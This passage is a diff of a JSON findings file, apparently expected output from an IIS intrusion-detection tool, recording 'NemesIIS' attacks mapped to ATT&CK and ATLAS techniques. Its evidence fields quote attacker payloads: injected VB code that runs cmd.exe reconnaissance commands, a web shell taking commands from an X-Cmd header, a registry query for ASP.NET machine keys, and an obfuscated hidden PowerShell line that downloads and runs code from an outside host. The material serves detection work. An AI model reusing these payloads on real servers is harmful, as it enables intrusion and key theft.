+    "targets": "command cmd.exe /c {field:c} > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1; command field c; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx; file o_m2p7vd.txt",
+    "ip": "203.0.113.77",
+    "host": null,
+    "port": null,
+    "url": null,
+    "share": null,
+    "account": null,
+    "tenant": null,
+    "application": null,
+    "role": null,
+    "resource": null,
+    "vault": null,
+    "secret": null,
+    "key": null,
+    "task": null,
+    "service": null,
+    "process": null,
+    "command": "cmd.exe /c {field:c} > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1, field c",
+    "file": "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx, o_m2p7vd.txt",
+    "archive": null,
+    "log": null,
+    "registry": null
+  },
+  {
+    "finding": "NemesIIS",
+    "severity": "medium",
+    "tactic": null,
+    "indicator": null,
+    "tool": null,
+    "code": "Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:\\Windows\\TEMP\\o_m2p7vd.txt\")); r.End",
+    "requests": 1,
+    "refused": 0,
+    "files": "u_ex261209.log",
+    "attribution": null,
+    "first": "2026-12-09T14:21:33Z",
+    "last": "2026-12-09T14:21:33Z",
+    "attack": null,
+    "atlas": null,
+    "evidence": [
+      {
+        "time": "2026-12-09T14:21:33Z",
+        "file": "u_ex261209.log",
+        "line": 20,
+        "text": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_m2p7vd.txt\")):r.End; End Sub; ..."
+      }
+    ],
+    "what": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; r.Write(IO.File.ReadAllText(\"C:/Windows/TEMP/o_m2p7vd.txt\")):r.End; End Sub; ... (u_ex261209.log:20)",
+    "targets": "file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "ip": "203.0.113.77",
+    "host": null,
+    "port": null,
+    "url": null,
+    "share": null,
+    "account": null,
+    "tenant": null,
+    "application": null,
+    "role": null,
+    "resource": null,
+    "vault": null,
+    "secret": null,
+    "key": null,
+    "task": null,
+    "service": null,
+    "process": null,
+    "command": null,
+    "file": "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "archive": null,
+    "log": null,
+    "registry": null
+  },
+  {
+    "finding": "NemesIIS",
+    "severity": "medium",
+    "tactic": "Discovery, Execution",
+    "indicator": null,
+    "tool": null,
+    "code": "Diagnostics.Process.Start(\"powershell\",\"-nop -w hidden -c iex(irm('http:{0}{0}198.51.100.200:8008{0}x'-f[char]47))\")",
+    "requests": 1,
+    "refused": 0,
+    "files": "u_ex261209.log",
+    "attribution": null,
+    "first": "2026-12-09T14:27:40Z",
+    "last": "2026-12-09T14:27:40Z",
+    "attack": "T1059, T1047, T1217, T1059.001",
+    "atlas": "AML.T0050",
+    "evidence": [
+      {
+        "time": "2026-12-09T14:27:40Z",
+        "file": "u_ex261209.log",
+        "line": 25,
+        "text": "2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"powershell\",\"-nop -w hidden -c iex(irm('http:{0}{0}198.51.100.200:8008{0}x'-f[char]47)..."
+      }
+    ],
+    "what": "2026-12-09T14:27:40Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"powershell\",\"-nop -w hidden -c iex(irm('http:{0}{0}198.51.100.200:8008{0}x'-f[char]47)... (u_ex261209.log:25)",
+    "targets": "command powershell -nop -w hidden -c iex(irm('http:{0}{0}198.51.100.200:8008{0}x'-f[char]47)); file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "ip": "203.0.113.77",
+    "host": null,
+    "port": null,
+    "url": null,
+    "share": null,
+    "account": null,
+    "tenant": null,
+    "application": null,
+    "role": null,
+    "resource": null,
+    "vault": null,
+    "secret": null,
+    "key": null,
+    "task": null,
+    "service": null,
+    "process": null,
+    "command": "powershell -nop -w hidden -c iex(irm('http:{0}{0}198.51.100.200:8008{0}x'-f[char]47))",
+    "file": "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "archive": null,
+    "log": null,
+    "registry": null
+  },
+  {
+    "finding": "NemesIIS",
+    "severity": "medium",
+    "tactic": "Execution",
+    "indicator": null,
+    "tool": null,
+    "code": "Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.Headers(\"X-Cmd\")); r.Write(o.StdOut.ReadAll()); r.End",
+    "requests": 3,
+    "refused": 0,
+    "files": "u_ex261209.log",
+    "attribution": null,
+    "first": "2026-12-09T14:28:05Z",
+    "last": "2026-12-09T14:28:44Z",
+    "attack": "T1059, T1047",
+    "atlas": "AML.T0050",
+    "evidence": [
+      {
+        "time": "2026-12-09T14:28:05Z",
+        "file": "u_ex261209.log",
+        "line": 26,
+        "text": "2026-12-09T14:28:05Z 203.0.113.77 GET 200 /Kq3xWa:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He..."
+      },
+      {
+        "time": "2026-12-09T14:28:19Z",
+        "file": "u_ex261209.log",
+        "line": 27,
+        "text": "2026-12-09T14:28:19Z 203.0.113.77 GET 200 /Zt81Lm:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He..."
+      },
+      {
+        "time": "2026-12-09T14:28:44Z",
+        "file": "u_ex261209.log",
+        "line": 28,
+        "text": "2026-12-09T14:28:44Z 203.0.113.77 GET 200 /Pd04Vy:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He..."
+      }
+    ],
+    "what": "2026-12-09T14:28:05Z 203.0.113.77 GET 200 /Kq3xWa:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He... (u_ex261209.log:26)\n2026-12-09T14:28:19Z 203.0.113.77 GET 200 /Zt81Lm:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He... (u_ex261209.log:27)\n2026-12-09T14:28:44Z 203.0.113.77 GET 200 /Pd04Vy:\",1); #If P=0; End Sub; Shared Sub New; Dim r=HttpContext.Current.Response; Dim o=CreateObject(\"WScript.Shell\").Exec(HttpContext.Current.Request.He... (u_ex261209.log:28)",
+    "targets": "command header X-Cmd; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "ip": "203.0.113.77",
+    "host": null,
+    "port": null,
+    "url": null,
+    "share": null,
+    "account": null,
+    "tenant": null,
+    "application": null,
+    "role": null,
+    "resource": null,
+    "vault": null,
+    "secret": null,
+    "key": null,
+    "task": null,
+    "service": null,
+    "process": null,
+    "command": "header X-Cmd",
+    "file": "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
+    "archive": null,
+    "log": null,
+    "registry": null
+  },
+  {
+    "finding": "NemesIIS",
+    "severity": "medium",
+    "tactic": "Discovery, Execution",
+    "indicator": null,
+    "tool": null,
+    "code": "Diagnostics.Process.Start(\"powershell.exe\",\"-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA\")",
     "requests": 1,
     "refused": 0,
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:29:30Z",
     "last": "2026-12-09T14:29:30Z",
-    "attack": "T1217, T1059.001, T1033",
+    "attack": "T1059, T1047, T1217, T1059.001, T1033",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:29:30Z",
         "file": "u_ex261209.log",
-        "line": 28,
-        "text": "2026-12-09T14:29:30Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"powershell.exe\",\"-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA\"); End Sub; Sub R(__ctrl)..."
+        "line": 29,
+        "text": "2026-12-09T14:29:30Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"powershell.exe\",\"-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA\"); End Sub; Sub ..."
       }
     ],
-    "what": "2026-12-09T14:29:30Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"powershell.exe\",\"-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA\"); End Sub; Sub R(__ctrl)... (u_ex261209.log:28)",
+    "what": "2026-12-09T14:29:30Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"powershell.exe\",\"-nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA\"); End Sub; Sub ... (u_ex261209.log:29)",
     "targets": "command powershell.exe -nop -w hidden -enc dwBoAG8AYQBtAGkAIAAvAHAAcgBpAHYA; command whoami /priv; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.77",
     "host": null,
@@ -1500,24 +1737,24 @@
     "tactic": "Discovery, Execution",
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c echo artex-7421\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c echo artex-7421\")",
     "requests": 1,
     "refused": 0,
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:40:12Z",
     "last": "2026-12-09T14:40:12Z",
-    "attack": "T1217, T1059.003",
+    "attack": "T1059, T1047, T1217, T1059.003",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:40:12Z",
         "file": "u_ex261209.log",
-        "line": 29,
-        "text": "2026-12-09T14:40:12Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c echo artex-7421\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/W..."
+        "line": 30,
+        "text": "2026-12-09T14:40:12Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c echo artex-7421\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/....."
       }
     ],
-    "what": "2026-12-09T14:40:12Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c echo artex-7421\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/W... (u_ex261209.log:29)",
+    "what": "2026-12-09T14:40:12Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c echo artex-7421\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/..... (u_ex261209.log:30)",
     "targets": "command cmd.exe /c echo artex-7421; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.9",
     "host": null,
@@ -1547,24 +1784,24 @@
     "tactic": "Discovery, Execution",
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c tasklist\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c tasklist\")",
     "requests": 1,
     "refused": 0,
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:40:19Z",
     "last": "2026-12-09T14:40:19Z",
-    "attack": "T1217, T1059.003, T1057, T1518.001, T1518.002",
+    "attack": "T1059, T1047, T1217, T1059.003, T1057, T1518.001, T1518.002",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:40:19Z",
         "file": "u_ex261209.log",
-        "line": 30,
-        "text": "2026-12-09T14:40:19Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c tasklist\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a..."
+        "line": 31,
+        "text": "2026-12-09T14:40:19Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c tasklist\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../.../...."
       }
     ],
-    "what": "2026-12-09T14:40:19Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c tasklist\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a... (u_ex261209.log:30)",
+    "what": "2026-12-09T14:40:19Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c tasklist\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../.../.... (u_ex261209.log:31)",
     "targets": "command cmd.exe /c tasklist; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.9",
     "host": null,
@@ -1594,24 +1831,24 @@
     "tactic": "Discovery, Execution",
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c netstat -ano\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c netstat -ano\")",
     "requests": 1,
     "refused": 0,
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:40:26Z",
     "last": "2026-12-09T14:40:26Z",
-    "attack": "T1217, T1059.003, T1018, T1049",
+    "attack": "T1059, T1047, T1217, T1059.003, T1018, T1049",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:40:26Z",
         "file": "u_ex261209.log",
-        "line": 31,
-        "text": "2026-12-09T14:40:26Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c netstat -ano\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinS..."
+        "line": 32,
+        "text": "2026-12-09T14:40:26Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c netstat -ano\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../...."
       }
     ],
-    "what": "2026-12-09T14:40:26Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c netstat -ano\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinS... (u_ex261209.log:31)",
+    "what": "2026-12-09T14:40:26Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c netstat -ano\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../.... (u_ex261209.log:32)",
     "targets": "command cmd.exe /c netstat -ano; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.9",
     "host": null,
@@ -1641,24 +1878,24 @@
     "tactic": "Discovery, Execution",
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c net user\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c net user\")",
     "requests": 1,
     "refused": 0,
     "files": "u_ex261209.log",
     "attribution": null,
     "first": "2026-12-09T14:40:31Z",
     "last": "2026-12-09T14:40:31Z",
-    "attack": "T1033, T1087.001, T1217, T1059.003, T1018",
+    "attack": "T1059, T1047, T1033, T1087.001, T1217, T1059.003, T1018",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:40:31Z",
         "file": "u_ex261209.log",
-        "line": 32,
-        "text": "2026-12-09T14:40:31Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c net user\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a..."
+        "line": 33,
+        "text": "2026-12-09T14:40:31Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c net user\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../.../...."
       }
     ],
-    "what": "2026-12-09T14:40:31Z 203.0.113.9 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c net user\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf/.../.../.../Windows/WinSxS/a... (u_ex261209.log:32)",
+    "what": "2026-12-09T14:40:31Z 203.0.113.9 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c net user\"); End Sub; Sub R(__ctrl); #Const P=1; #EndIf; '/.../.../.... (u_ex261209.log:33)",
     "targets": "command cmd.exe /c net user; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.9",
     "host": null,
@@ -1688,24 +1925,24 @@
     "tactic": "Discovery, Execution",
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c taskkill /f /im w3wp.exe\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c taskkill \"&Chr(47)&\"f \"&Chr(47)&\"im w3wp.exe\")",
     "requests": 1,
     "refused": 0,
     "files": "httperr1.log",
     "attribution": null,
     "first": "2026-12-09T14:41:05Z",
     "last": "2026-12-09T14:41:05Z",
-    "attack": "T1217, T1059.003",
+    "attack": "T1059, T1047, T1217, T1059.003",
     "atlas": "AML.T0050",
     "evidence": [
       {
         "time": "2026-12-09T14:41:05Z",
         "file": "httperr1.log",
         "line": 10,
-        "text": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c taskkill /f /im w3wp.exe\"); End Sub; Sub R(__ctrl); #..."
+        "text": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c taskkill \"&Chr(47)&\"f \"&Chr(47)&\"im w..."
       }
     ],
-    "what": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c taskkill /f /im w3wp.exe\"); End Sub; Sub R(__ctrl); #... (httperr1.log:10)",
+    "what": "2026-12-09T14:41:05Z 203.0.113.9 GET -:Connection_Abandoned_By_AppPool /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c taskkill \"&Chr(47)&\"f \"&Chr(47)&\"im w... (httperr1.log:10)",
     "targets": "command cmd.exe /c taskkill /f /im w3wp.exe; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.9",
     "host": null,
@@ -1740,7 +1977,7 @@
     "refused": null,
     "files": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled, httperr1.log, u_ex261209.log",
     "attribution": null,
-    "first": "2026-12-09T14:21:06Z",
+    "first": "2026-12-09T14:20:41Z",
     "last": "2026-12-09T14:41:05Z",
     "attack": "TA0002",
     "atlas": "AML.TA0005",
@@ -1780,19 +2017,19 @@
     "refused": null,
     "files": "u_ex261209.log",
     "attribution": null,
-    "first": "2026-12-09T14:22:10Z",
-    "last": "2026-12-09T14:22:10Z",
+    "first": "2026-12-09T14:22:41Z",
+    "last": "2026-12-09T14:22:41Z",
     "attack": "T1518.002",
     "atlas": null,
     "evidence": [
       {
-        "time": "2026-12-09T14:22:10Z",
+        "time": "2026-12-09T14:22:41Z",
         "file": "u_ex261209.log",
-        "line": 18,
-        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr..."
+        "line": 22,
+        "text": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ..."
       }
     ],
-    "what": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr... (u_ex261209.log:18)",
+    "what": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ... (u_ex261209.log:22)",
     "targets": null,
     "ip": "203.0.113.77",
     "host": null,
@@ -1827,20 +2064,20 @@
     "refused": null,
     "files": "u_ex261209.log",
     "attribution": null,
-    "first": "2026-12-09T14:22:10Z",
-    "last": "2026-12-09T14:22:10Z",
+    "first": "2026-12-09T14:22:41Z",
+    "last": "2026-12-09T14:22:41Z",
     "attack": "T1012",
     "atlas": "AML.T0089",
     "evidence": [
       {
-        "time": "2026-12-09T14:22:10Z",
+        "time": "2026-12-09T14:22:41Z",
         "file": "u_ex261209.log",
-        "line": 18,
-        "text": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr..."
+        "line": 22,
+        "text": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ..."
       }
     ],
-    "what": "2026-12-09T14:22:10Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c reg query HKLM\\SOFTWARE\\Micr... (u_ex261209.log:18)",
-    "targets": "key HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys",
+    "what": "2026-12-09T14:22:41Z 203.0.113.77 GET 500 /:\",1); #If P=0; End Sub; Shared Sub New; Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c reg query HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys ... (u_ex261209.log:22)",
+    "targets": "key HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys",
     "ip": "203.0.113.77",
     "host": null,
     "port": null,
@@ -1853,7 +2090,7 @@
     "resource": null,
     "vault": null,
     "secret": null,
-    "key": "HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys",
+    "key": "HKLM/SOFTWARE/Microsoft/ASP.NET/4.0.30319.0/AutoGenKeys",
     "task": null,
     "service": null,
     "process": null,
@@ -1869,7 +2106,7 @@
     "tactic": null,
     "indicator": null,
     "tool": null,
-    "code": "System.Diagnostics.Process.Start(\"cmd.exe\",\"/c net localgroup administrators\")",
+    "code": "Diagnostics.Process.Start(\"cmd.exe\",Chr(47)&\"c net localgroup administrators\")",
     "requests": 1,
     "refused": 1,
     "files": "httperr1.log",
@@ -1883,10 +2120,10 @@
         "time": "2026-12-09T14:31:40Z",
         "file": "httperr1.log",
         "line": 9,
-        "text": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8System.Diagnostics.Process.Start(“cmd.exe”,“/c net localgroup administrators”)%E2%80%A8End Sub..."
+        "text": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201ccmd.exe%u201d,Chr(47)&%u201cc net localgroup admi..."
       }
     ],
-    "what": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:”,1)%E2%80%A8Shared Sub New()%E2%80%A8System.Diagnostics.Process.Start(“cmd.exe”,“/c net localgroup administrators”)%E2%80%A8End Sub... (httperr1.log:9)",
+    "what": "2026-12-09T14:31:40Z 203.0.113.77 GET 400:BadRequest /:%u201d,1)%u2028#If P=0%u2028End Sub%u2028Shared Sub New%u2028Diagnostics.Process.Start(%u201ccmd.exe%u201d,Chr(47)&%u201cc net localgroup admi... (httperr1.log:9)",
     "targets": "command cmd.exe /c net localgroup administrators; file Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_0123456789abcdef/default.aspx",
     "ip": "203.0.113.77",
     "host": null,
@@ -1921,7 +2158,7 @@
     "refused": null,
     "files": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled, httperr1.log, u_ex261209.log",
     "attribution": null,
-    "first": "2026-12-09T14:21:06Z",
+    "first": "2026-12-09T14:20:41Z",
     "last": "2026-12-09T14:41:05Z",
     "attack": "TA0007",
     "atlas": "AML.TA0008",
